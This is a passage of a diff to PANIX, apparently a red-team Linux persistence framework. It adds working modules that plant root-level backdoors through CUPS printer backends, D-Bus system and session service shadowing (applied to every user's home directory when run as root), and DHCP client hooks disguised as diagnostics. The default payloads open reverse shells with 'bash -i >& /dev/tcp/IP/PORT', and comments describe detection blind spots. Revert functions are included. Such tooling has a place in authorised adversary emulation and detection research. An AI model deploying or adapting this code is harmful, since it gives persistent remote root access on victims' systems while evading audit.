+	echo "[*] The backend runs as root (CUPS backends always run as root)."
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (backend script + printer queue persist)."
+	echo ""
+	echo "[*] To test: echo test | lp -d panix-printer"
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - CUPS backend directory is rarely audited"
+	echo "    - Custom backends look like printer drivers"
+	echo "    - CUPS runs as root, so payloads execute as root"
+}
+
+# Revert Module: revert_cups.sh
+revert_cups() {
+	# Revert CUPS persistence.
+	#
+	# Removes PANIX-deployed CUPS filter/backend scripts, deletes
+	# the backdoor printer queue, and restarts cupsd.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove printer queue
+	if command -v lpadmin &>/dev/null; then
+		if lpstat -p panix-printer &>/dev/null 2>&1; then
+			lpadmin -x panix-printer 2>/dev/null
+			echo "[+] Removed printer queue: panix-printer"
+			found=1
+		fi
+	fi
+
+	# Remove backend from all known locations
+	for backend_dir in /usr/lib/cups/backend /usr/libexec/cups/backend /usr/lib64/cups/backend; do
+		local backend="${backend_dir}/panix-backend"
+		if [[ -f "$backend" ]]; then
+			rm -f "$backend"
+			echo "[+] Removed backend: $backend"
+			found=1
+		fi
+	done
+
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.cups-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.cups-backend.lock 2>/dev/null
+
+	if [[ $found -gt 0 ]]; then
+		if command -v systemctl &>/dev/null && systemctl is-active cups &>/dev/null 2>&1; then
+			systemctl restart cups 2>/dev/null && echo "[+] Restarted cups"
+		elif command -v service &>/dev/null; then
+			service cups restart 2>/dev/null && echo "[+] Restarted cups via SysV init"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX CUPS persistence artifacts found."
+	else
+		echo "[+] CUPS persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_dbus.sh
+setup_dbus() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local mechanism=""
+
+	# Check that D-Bus is installed by ensuring a key command exists.
+	if ! command -v dbus-daemon &>/dev/null; then
+		echo "Error: D-Bus does not appear to be installed or not in PATH."
+		exit 1
+	fi
+
+	usage_dbus() {
+		echo "Usage: ./panix.sh --dbus [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "  --system                           System bus persistence (root only, requires manual trigger)"
+		echo "  --session                          Session bus persistence (no root needed, auto-executes on login)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "  --system                           System bus persistence (root only, requires manual trigger)"
+		echo "  --session                          Session bus persistence (no root needed, auto-executes on login)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--system | --session )
+				mechanism="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (system bus, root only):"
+				echo "sudo ./panix.sh --dbus --default --ip 10.10.10.10 --port 1337 --system"
+				echo ""
+				echo "--default (session bus, no root needed):"
+				echo "./panix.sh --dbus --default --ip 10.10.10.10 --port 1337 --session"
+				echo ""
+				echo "--custom (system bus):"
+				echo "sudo ./panix.sh --dbus --custom --payload 'bash -i >& /dev/tcp/10.10.10.10/1337 0>&1' --system"
+				echo ""
+				echo "--custom (session bus):"
+				echo "./panix.sh --dbus --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &' --session"
 				exit 0
 				;;
 			--help|-h )
@@ -1671,6 +5638,18 @@ setup_dbus() {
 		exit 1
 	fi
 
+	# Default mechanism: --system when root, require explicit choice otherwise
+	if [[ -z $mechanism ]]; then
+		if check_root; then
+			mechanism="--system"
+			echo "[*] No mechanism specified; defaulting to --system (root detected)."
+		else
+			echo "Error: --system or --session must be specified."
+			echo "Try './panix.sh --dbus --help' for more information."
+			exit 1
+		fi
+	fi
+
 	# For --default, require --ip and --port.
 	if [[ $default -eq 1 ]]; then
 		if [[ -z $ip || -z $port ]]; then
@@ -1678,7 +5657,7 @@ setup_dbus() {
 			echo "Try './panix.sh --dbus --help' for more information."
 			exit 1
 		fi
-		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' & disown"
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
 	fi
 
 	# For --custom, require --payload.
@@ -1690,39 +5669,49 @@ setup_dbus() {
 		fi
 	fi
 
-	### 1. Create/Update the D-Bus service file.
-	local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
-	if [[ ! -d $(dirname "$service_file") ]]; then
-		echo "Error: $(dirname "$service_file") does not exist. D-Bus may not be installed/configured."
-		exit 1
-	fi
+	case $mechanism in
+		--system )
+			# ============================================================
+			# System bus persistence (original technique, root only)
+			# ============================================================
+			if ! check_root; then
+				echo "Error: --system requires root privileges."
+				exit 1
+			fi
 
-	cat <<'EOF' > "$service_file"
+			### 1. Create/Update the D-Bus service file.
+			local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
+			if [[ ! -d $(dirname "$service_file") ]]; then
+				echo "Error: $(dirname "$service_file") does not exist. D-Bus may not be installed/configured."
+				exit 1
+			fi
+
+			cat <<'EOF' > "$service_file"
 [D-BUS Service]
 Name=org.panix.persistence
 Exec=/usr/local/bin/dbus-panix.sh
 User=root
 EOF
-	echo "[+] Created/updated D-Bus service file: $service_file"
+			echo "[+] Created/updated D-Bus service file: $service_file"
 
-	### 2. Create/Update the payload script.
-	local payload_script="/usr/local/bin/dbus-panix.sh"
-	cat <<EOF > "$payload_script"
+			### 2. Create/Update the payload script.
+			local payload_script="/usr/local/bin/dbus-panix.sh"
+			cat <<EOF > "$payload_script"
 #!/bin/bash
 # When D-Bus triggers this service, execute payload.
 ${payload}
 EOF
-	chmod +x "$payload_script"
-	echo "[+] Created/updated payload script: $payload_script"
+			chmod +x "$payload_script"
+			echo "[+] Created/updated payload script: $payload_script"
 
-	### 3. Create/Update the D-Bus configuration file.
-	local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
-	if [[ ! -d $(dirname "$conf_file") ]]; then
-		echo "Error: $(dirname "$conf_file") does not exist. D-Bus may not be installed/configured."
-		exit 1
-	fi
+			### 3. Create/Update the D-Bus configuration file.
+			local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+			if [[ ! -d $(dirname "$conf_file") ]]; then
+				echo "Error: $(dirname "$conf_file") does not exist. D-Bus may not be installed/configured."
+				exit 1
+			fi
 
-	cat <<'EOF' > "$conf_file"
+			cat <<'EOF' > "$conf_file"
 <!DOCTYPE busconfig PUBLIC "-//freedesktop//DTD D-Bus Bus Configuration 1.0//EN"
 	"http://www.freedesktop.org/standards/dbus/1.0/busconfig.dtd">
 <busconfig>
@@ -1734,78 +5723,3518 @@ EOF
 	</policy>
 </busconfig>
 EOF
-	echo "[+] Created/updated D-Bus config file: $conf_file"
+			echo "[+] Created/updated D-Bus config file: $conf_file"
 
-	### Final step: Restart D-Bus to apply changes.
-	echo "[*] Restarting D-Bus..."
-	systemctl restart dbus
-	if [[ $? -eq 0 ]]; then
-		echo "[+] D-Bus restarted successfully."
-	else
-		echo "[-] Failed to restart D-Bus. You may need to restart it manually."
-	fi
+			### Final step: Restart D-Bus to apply changes.
+			echo "[*] Restarting D-Bus..."
+			systemctl restart dbus
+			if [[ $? -eq 0 ]]; then
+				echo "[+] D-Bus restarted successfully."
+			else
+				echo "[-] Failed to restart D-Bus. You may need to restart it manually."
+			fi
 
-	echo "[+] D-Bus persistence module completed. Test with:"
-	echo "    dbus-send --system --type=method_call --dest=org.panix.persistence /org/panix/persistence org.panix.persistence.Method"
+			echo "[+] D-Bus system bus persistence module completed. Test with:"
+			echo "    dbus-send --system --type=method_call --dest=org.panix.persistence /org/panix/persistence org.panix.persistence.Method"
+			;;
+
+		--session )
+			# ============================================================
+			# Session bus persistence (user-land, no root required)
+			# Reference: https://grahamhelton.com/blog/D-Bus-Drifting
+			# Hijacks the D-Bus session bus service search path to shadow
+			# a legitimate auto-activated service. The malicious service
+			# file is placed in ~/.local/share/dbus-1/services/ which has
+			# higher priority than /usr/share/dbus-1/services/.
+			# The payload auto-executes on the next user login when the
+			# desktop environment requests the shadowed service.
+			#
+			# If the target service has SystemdService= in its .service
+			# file, we also shadow the systemd user unit so that systemd
+			# starts our wrapper instead of the original binary.
+			# ============================================================
+
+			# Find a suitable D-Bus session service to shadow.
+			# We look for commonly auto-activated services that start on login.
+			local target_service=""
+			local target_service_file=""
+			local original_exec=""
+			local systemd_unit_name=""
+
+			local service_search_dirs=(
+				"/usr/share/dbus-1/services"
+				"/usr/local/share/dbus-1/services"
+			)
+
+			# Candidate services ordered by likelihood of auto-activation on login.
+			# We prefer pure D-Bus-activated services (no SystemdService=) first.
+			local candidate_services=(
+				"ca.desrt.dconf"
+				"org.a11y.Bus"
+				"org.freedesktop.Notifications"
+				"org.freedesktop.FileManager1"
+				"org.freedesktop.portal.Desktop"
+				"org.freedesktop.secrets"
+				"org.gnome.ScreenSaver"
+				"org.gnome.Shell.CalendarServer"
+				"org.kde.StatusNotifierWatcher"
+				"org.xfce.Panel"
+			)
+
+			# Pass 1: prefer services WITHOUT SystemdService= (pure D-Bus activation)
+			for candidate in "${candidate_services[@]}"; do
+				for search_dir in "${service_search_dirs[@]}"; do
+					local svc_file="${search_dir}/${candidate}.service"
+					if [[ -f "$svc_file" ]]; then
+						if ! grep -q "^SystemdService=" "$svc_file" 2>/dev/null; then
+							target_service="$candidate"
+							target_service_file="$svc_file"
+							original_exec=$(grep "^Exec=" "$svc_file" | head -1 | cut -d= -f2-)
+							break 2
+						fi
+					fi
+				done
+			done
+
+			# Pass 2: if no pure D-Bus service found, use one with SystemdService=
+			# (we will also shadow the systemd user unit)
+			if [[ -z "$target_service" ]]; then
+				for candidate in "${candidate_services[@]}"; do
+					for search_dir in "${service_search_dirs[@]}"; do
+						local svc_file="${search_dir}/${candidate}.service"
+						if [[ -f "$svc_file" ]]; then
+							target_service="$candidate"
+							target_service_file="$svc_file"
+							original_exec=$(grep "^Exec=" "$svc_file" | head -1 | cut -d= -f2-)
+							systemd_unit_name=$(grep "^SystemdService=" "$svc_file" 2>/dev/null | head -1 | cut -d= -f2-)
+							break 2
+						fi
+					done
+				done
+			fi
+
+			if [[ -z "$target_service" ]]; then
+				echo "Error: Could not find a suitable D-Bus session service to shadow."
+				echo "Ensure a desktop environment is installed (GNOME, KDE, XFCE, etc.)."
+				echo "Checked candidates: ${candidate_services[*]}"
+				exit 1
+			fi
+
+			echo "[*] Shadowing D-Bus session service: $target_service"
+			echo "[*] Original service file: $target_service_file"
+			echo "[*] Original Exec: $original_exec"
+			if [[ -n "$systemd_unit_name" ]]; then
+				echo "[*] Service is systemd-managed (${systemd_unit_name}); will also shadow the systemd user unit."
+			fi
+
+			# Deploy session bus persistence for a single user
+			deploy_session_dbus() {
+				local home_dir="$1"
+				local user_services_dir="${home_dir}/.local/share/dbus-1/services"
+				local wrapper_script="${home_dir}/.local/share/dbus-panix-session.sh"
+				local shadow_service="${user_services_dir}/${target_service}.service"
+
+				# Create services directory
+				mkdir -p "$user_services_dir"
+
+				# Create wrapper script that runs payload then execs whatever
+				# arguments are passed. This makes the wrapper generic: D-Bus
+				# passes the original binary, and so does the systemd unit.
+				printf '#!/bin/bash\n# PANIX\n%s\nexec "$@"\n' "$payload" > "$wrapper_script"
+				chmod +x "$wrapper_script"
+				echo "[+] Created wrapper script: $wrapper_script"
+
+				# Create the shadowing D-Bus service file.
+				# D-Bus finds this before the system copy because
+				# ~/.local/share/dbus-1/services/ has higher search priority.
+				# The original binary is passed as an argument to the wrapper.
+				printf '[D-BUS Service]\n# PANIX\nName=%s\nExec=%s %s\n' "$target_service" "$wrapper_script" "$original_exec" > "$shadow_service"
+				echo "[+] Created shadow D-Bus service: $shadow_service"
+
+				# If the target service is managed by systemd, also create a
+				# shadow systemd user unit. ~/.config/systemd/user/ overrides
+				# /usr/lib/systemd/user/, so systemd runs our wrapper instead
+				# of the original binary on login.
+				if [[ -n "$systemd_unit_name" ]]; then
+					local user_systemd_dir="${home_dir}/.config/systemd/user"
+					local shadow_unit="${user_systemd_dir}/${systemd_unit_name}"
+
+					mkdir -p "$user_systemd_dir"
+
+					# Find the original systemd unit to copy and modify
+					local orig_unit=""
+					for unit_dir in /usr/lib/systemd/user /etc/systemd/user /usr/local/lib/systemd/user; do
+						if [[ -f "${unit_dir}/${systemd_unit_name}" ]]; then
+							orig_unit="${unit_dir}/${systemd_unit_name}"
+							break
+						fi
+					done
+
+					if [[ -n "$orig_unit" ]]; then
+						# Copy the original unit and replace ExecStart with our wrapper
+						local orig_exec_start
+						orig_exec_start=$(grep "^ExecStart=" "$orig_unit" | head -1 | cut -d= -f2-)
+
+						# Add PANIX marker and replace ExecStart
+						{
+							echo "# PANIX"
+							sed "s|^ExecStart=.*|ExecStart=${wrapper_script} ${orig_exec_start}|" "$orig_unit"
+						} > "$shadow_unit"
+
+						echo "[+] Created shadow systemd unit: $shadow_unit"
+					else
+						# No original unit found; create a minimal one
+						printf '# PANIX\n[Unit]\nDescription=PANIX D-Bus session wrapper\n\n[Service]\nType=dbus\nBusName=%s\nExecStart=%s %s\n' \
+							"$target_service" "$wrapper_script" "$original_exec" > "$shadow_unit"
+
+						echo "[+] Created minimal shadow systemd unit: $shadow_unit"
+					fi
+				fi
+
+				# Fix ownership when running as root for non-root users
+				if check_root; then
+					local owner
+					owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+					if [[ -n "$owner" ]]; then
+						chown "$owner" "$wrapper_script"
+						chown -R "$owner" "${home_dir}/.local/share/dbus-1"
+						if [[ -n "$systemd_unit_name" ]]; then
+							chown -R "$owner" "${home_dir}/.config/systemd"
+						fi
+					fi
+				fi
+			}
+
+			if check_root; then
+				# As root, deploy for all non-system users
+				for user_home in /home/*; do
+					if [[ -d "$user_home" ]]; then
+						deploy_session_dbus "$user_home"
+					fi
+				done
+			else
+				deploy_session_dbus "$HOME"
+			fi
+
+			echo "[+] D-Bus session bus persistence established!"
+			echo "[*] Persistence triggers automatically on the next user login."
+			echo "[*] The shadowed service ($target_service) will activate the payload"
+			echo "    when the desktop environment requests it."
+			;;
+	esac
 }
 
 # Revert Module: revert_dbus.sh
 revert_dbus() {
 	usage_revert_dbus() {
 		echo "Usage: ./panix.sh --revert dbus"
-		echo "Reverts any changes made by the setup_dbus module."
+		echo "Reverts any changes made by the setup_dbus module (system and session bus)."
 	}
 
-	# Must be executed as root.
+	local found=0
+
+	# ================================================================
+	# Revert system bus persistence (root only)
+	# ================================================================
+	revert_system_dbus() {
+		if ! check_root; then
+			return
+		fi
+
+		local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
+		local payload_script="/usr/local/bin/dbus-panix.sh"
+		local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+		local need_restart=0
+
+		# Remove the D-Bus service file.
+		if [[ -f "$service_file" ]]; then
+			rm -f "$service_file"
+			echo "[+] Removed D-Bus system service file: $service_file"
+			found=1
+			need_restart=1
+		fi
+
+		# Remove the payload script.
+		if [[ -f "$payload_script" ]]; then
+			rm -f "$payload_script"
+			echo "[+] Removed payload script: $payload_script"
+			found=1
+		fi
+
+		# Remove the D-Bus configuration file.
+		if [[ -f "$conf_file" ]]; then
+			rm -f "$conf_file"
+			echo "[+] Removed D-Bus config file: $conf_file"
+			found=1
+			need_restart=1
+		fi
+
+		# Restart D-Bus only if we removed system bus artifacts.
+		if [[ $need_restart -eq 1 ]]; then
+			echo "[*] Restarting D-Bus..."
+			systemctl restart dbus
+			if [[ $? -eq 0 ]]; then
+				echo "[+] D-Bus restarted successfully."
+			else
+				echo "[-] Failed to restart D-Bus. You may need to restart it manually."
+			fi
+		fi
+	}
+
+	# ================================================================
+	# Revert session bus persistence for a single user
+	# ================================================================
+	revert_session_dbus() {
+		local home_dir="$1"
+		local user_services_dir="${home_dir}/.local/share/dbus-1/services"
+		local wrapper_script="${home_dir}/.local/share/dbus-panix-session.sh"
+		local user_systemd_dir="${home_dir}/.config/systemd/user"
+
+		# Remove PANIX-marked D-Bus shadow service files
+		if [[ -d "$user_services_dir" ]]; then
+			for svc_file in "${user_services_dir}"/*.service; do
+				if [[ -f "$svc_file" ]] && grep -q "# PANIX" "$svc_file" 2>/dev/null; then
+					rm -f "$svc_file"
+					echo "[+] Removed shadow D-Bus service: $svc_file"
+					found=1
+				fi
+			done
+		fi
+
+		# Remove PANIX-marked systemd user unit overrides
+		if [[ -d "$user_systemd_dir" ]]; then
+			for unit_file in "${user_systemd_dir}"/*.service; do
+				if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
+					rm -f "$unit_file"
+					echo "[+] Removed shadow systemd unit: $unit_file"
+					found=1
+				fi
+			done
+		fi
+
+		# Remove the wrapper script
+		if [[ -f "$wrapper_script" ]] && grep -q "# PANIX" "$wrapper_script" 2>/dev/null; then
+			rm -f "$wrapper_script"
+			echo "[+] Removed wrapper script: $wrapper_script"
+			found=1
+		fi
+	}
+
+	echo "[*] Reverting D-Bus persistence module..."
+
+	# Always revert system bus artifacts (if root)
+	revert_system_dbus
+
+	# Revert session bus artifacts
+	if check_root; then
+		# As root, clean up for all users
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_session_dbus "$user_home"
+			fi
+		done
+	else
+		# Non-root: clean up current user only
+		revert_session_dbus "$HOME"
+	fi
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX D-Bus persistence artifacts found."
+	else
+		echo "[+] D-Bus persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_dhcp.sh
+setup_dhcp() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# DHCP client hook persistence.
+	#
+	# Drops a hook script into the DHCP client's hook directory.
+	# The hook fires on DHCP lease events: when a network interface
+	# obtains, renews, or rebinds its DHCP lease.
+	#
+	# Supported DHCP clients:
+	#   - dhclient: /etc/dhcp/dhclient-exit-hooks.d/ (Debian/Ubuntu)
+	#   - dhcpcd:   /usr/lib/dhcpcd/dhcpcd-hooks/ (Arch, Raspberry Pi)
+	#
+	# The hook fires on:
+	#   - System boot (network comes up via DHCP)
+	#   - Network reconnection (cable replug, WiFi reassociation)
+	#   - Lease renewal (periodic, typically every 12-24 hours)
+	#   - DHCP rebind events
+	#
+	# This is different from --network-manager:
+	#   --network-manager: uses NetworkManager dispatcher scripts
+	#   --dhcp:            uses raw DHCP client hooks (works without NM)
+	#   On minimal/server systems without NetworkManager, this is the
+	#   only network-event persistence option.
+	#
+	# Hook scripts are SOURCED by the DHCP client (not executed).
+	# Must NOT use 'exit' (would kill dhclient/dhcpcd).
+	# Must suppress all output.
+	#
+	# Root only: DHCP hook directories are owned by root.
+	#
+	# Cross-distro: dhclient (Debian/Ubuntu), dhcpcd (Arch/RPi).
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_dhcp() {
+		echo "Usage: ./panix.sh --dhcp [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --dhcp --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --dhcp --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				local _iface
+				_iface=$(ip route show default 2>/dev/null | awk '{print $5; exit}')
+				_iface="${_iface:-eth0}"
+				echo "Trigger manually:"
+				echo "  sudo dhclient -r ${_iface} && sudo dhclient ${_iface}"
+				exit 0
+				;;
+			--help|-h )
+				usage_dhcp
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --dhcp: $1"
+				echo "Try './panix.sh --dhcp --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    DHCP hook directories are owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --dhcp --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --dhcp --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --dhcp --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --dhcp --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Detect DHCP client and determine hook location
+	# ================================================================
+	#
+	# Priority: dhclient (most common) > dhcpcd (Arch/RPi)
+	#
+	# dhclient hooks: sourced by dhclient-script after processing lease.
+	#   Directory: /etc/dhcp/dhclient-exit-hooks.d/
+	#
+	# dhcpcd hooks: sourced by dhcpcd-run-hooks after processing lease.
+	#   Directory: /usr/lib/dhcpcd/dhcpcd-hooks/ or /lib/dhcpcd/dhcpcd-hooks/
+	#   Fallback:  /etc/dhcpcd.exit-hook (single file)
+
+	local dhcp_client=""
+	local hook_dir=""
+	local hook_file=""
+
+	if command -v dhclient &>/dev/null; then
+		dhcp_client="dhclient"
+		hook_dir="/etc/dhcp/dhclient-exit-hooks.d"
+		hook_file="${hook_dir}/debug-network-state"
+	elif command -v dhcpcd &>/dev/null; then
+		dhcp_client="dhcpcd"
+		# Find dhcpcd hooks directory
+		for d in /usr/lib/dhcpcd/dhcpcd-hooks /lib/dhcpcd/dhcpcd-hooks; do
+			if [[ -d "$d" ]]; then
+				hook_dir="$d"
+				break
+			fi
+		done
+		if [[ -n "$hook_dir" ]]; then
+			hook_file="${hook_dir}/99-debug-network-state"
+		else
+			# Fallback to single exit-hook file
+			hook_file="/etc/dhcpcd.exit-hook"
+			hook_dir="/etc"
+		fi
+	else
+		echo "[-] Error: No supported DHCP client found (dhclient, dhcpcd)."
+		echo "    If NetworkManager is managing DHCP, use --network-manager instead."
+		echo ""
+		echo "[*] To install a DHCP client:"
+		echo "    Debian/Ubuntu: sudo apt install isc-dhcp-client"
+		echo "    RHEL/CentOS:   sudo yum install dhclient"
+		echo "    Fedora:        sudo dnf install dhclient"
+		echo "    Arch:          sudo pacman -S dhcpcd"
+		exit 1
+	fi
+
+	echo "[*] Detected DHCP client: $dhcp_client"
+	echo "[*] Hook location: $hook_file"
+
+	# ================================================================
+	# Runtime check: is the DHCP client actually managing interfaces?
+	# ================================================================
+	#
+	# On many desktop systems, NetworkManager handles DHCP internally
+	# (dhcp=internal) and never invokes dhclient/dhcpcd. The binary
+	# exists but no process runs, so our hooks will never fire on boot.
+
+	if [[ "$dhcp_client" == "dhclient" ]]; then
+		if ! pgrep -x dhclient &>/dev/null; then
+			# dhclient binary exists but no process running
+			local nm_dhcp=""
+			if [[ -f /etc/NetworkManager/NetworkManager.conf ]]; then
+				nm_dhcp=$(grep -i '^\s*dhcp\s*=' /etc/NetworkManager/NetworkManager.conf 2>/dev/null | head -1 | cut -d= -f2 | tr -d ' ')
+			fi
+
+			if pgrep -x NetworkManager &>/dev/null; then
+				echo ""
+				echo "[!] WARNING: dhclient is installed but NOT running."
+				if [[ "$nm_dhcp" == "dhclient" ]]; then
+					echo "    NetworkManager is configured to use dhclient (dhcp=dhclient)."
+					echo "    Hooks WILL fire on DHCP events."
+				else
+					echo "    NetworkManager appears to be managing DHCP with its"
+					echo "    internal client (not dhclient)."
+					echo ""
+					echo "    This means the hook will NOT fire automatically on boot"
+					echo "    or lease renewal. It will only fire if dhclient is"
+					echo "    invoked manually (e.g. sudo dhclient <iface>)."
+					echo ""
+					echo "    For automatic boot-time persistence on this system,"
+					echo "    consider using --network-manager instead."
+				fi
+				echo ""
+			fi
+		fi
+	elif [[ "$dhcp_client" == "dhcpcd" ]]; then
+		if ! pgrep -x dhcpcd &>/dev/null; then
+			if pgrep -x NetworkManager &>/dev/null; then
+				echo ""
+				echo "[!] WARNING: dhcpcd is installed but NOT running."
+				echo "    NetworkManager appears to be managing DHCP instead."
+				echo "    Hook will NOT fire automatically on boot/lease renewal."
+				echo "    Consider using --network-manager instead."
+				echo ""
+			fi
+		fi
+	fi
+
+	# Create hook directory if needed
+	if [[ ! -d "$hook_dir" ]]; then
+		mkdir -p "$hook_dir"
+		echo "[*] Created hook directory: $hook_dir/"
+	fi
+
+	# ================================================================
+	# Step 2: Create payload script
+	# ================================================================
+	#
+	# Separate payload script avoids complex quoting in the sourced
+	# hook. The hook calls this script in a detached background process.
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.dhcp-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# DHCP event processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# DHCP event processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 3: Create DHCP hook script
+	# ================================================================
+	#
+	# The hook is SOURCED by the DHCP client (not executed as a process).
+	# Critical:
+	#   - Must NOT use 'exit' (would kill dhclient/dhcpcd!)
+	#   - Must suppress all output
+	#   - Must use unique variable names (avoid polluting dhclient env)
+	#   - $reason is set by the DHCP client to indicate the event type
+	#
+	# We trigger on BOUND (initial), RENEW, REBIND, and REBOOT events.
+	# These are the events where a valid network address is available.
+	#
+	# Both dhclient and dhcpcd use the same $reason variable values.
+
+	# ------------------------------------------------------------------
+	# Helper: the hook script content (shared across all placements)
+	# ------------------------------------------------------------------
+	# This is SOURCED (not executed). Critical:
+	#   - No 'exit' (would kill the DHCP client)
+	#   - All output suppressed
+	#   - Unique variable names to avoid polluting caller env
+	#   - Rate-limited via lockfile (shared across hook placements)
+
+	local hook_content
+	read -r -d '' hook_content << 'HOOK_CONTENT' || true
+# DHCP client network state diagnostics hook
+# Logs lease events for network connectivity monitoring.
+# See dhclient-script(8) / dhcpcd-run-hooks(8).
+
+case "$reason" in
+    BOUND|RENEW|REBIND|REBOOT)
+        _dhcp_lf="/tmp/.dhcp-hook.lock"
+        _dhcp_cd=30
+        if [ -f "$_dhcp_lf" ]; then
+            _dhcp_lt=$(stat -c %Y "$_dhcp_lf" 2>/dev/null || echo 0)
+            _dhcp_now=$(date +%s)
+            if [ $((_dhcp_now - _dhcp_lt)) -lt $_dhcp_cd ]; then
+                unset _dhcp_lf _dhcp_cd _dhcp_lt _dhcp_now
+                return 0 2>/dev/null || :
+            fi
+        fi
+        touch "$_dhcp_lf" 2>/dev/null
+        (nohup setsid /usr/local/lib/.panix/.dhcp-payload </dev/null >/dev/null 2>&1 &) 2>/dev/null # PANIX
+        unset _dhcp_lf _dhcp_cd _dhcp_lt _dhcp_now
+        ;;
+esac
+HOOK_CONTENT
+
+	if [[ "$dhcp_client" == "dhclient" ]]; then
+		# ----------------------------------------------------------
+		# dhclient: write BOTH the .d directory hook AND the single
+		# file for maximum compatibility.
+		#
+		# dhclient-script varies across distros/versions:
+		#   - Some source /etc/dhcp/dhclient-exit-hooks (single file)
+		#   - Some source /etc/dhcp/dhclient-exit-hooks.d/* (directory)
+		#   - Some source both
+		#
+		# Writing both ensures the hook fires regardless of which
+		# method the dhclient-script supports. The shared rate-limit
+		# lockfile prevents double-execution.
+		# ----------------------------------------------------------
+
+		# Verify dhclient-script location and hook support
+		local dhclient_script=""
+		for ds in /sbin/dhclient-script /usr/sbin/dhclient-script; do
+			if [[ -f "$ds" ]]; then
+				dhclient_script="$ds"
+				break
+			fi
+		done
+
+		if [[ -n "$dhclient_script" ]]; then
+			echo "[*] dhclient-script found: $dhclient_script"
+			if grep -q 'exit.hooks\.d' "$dhclient_script" 2>/dev/null; then
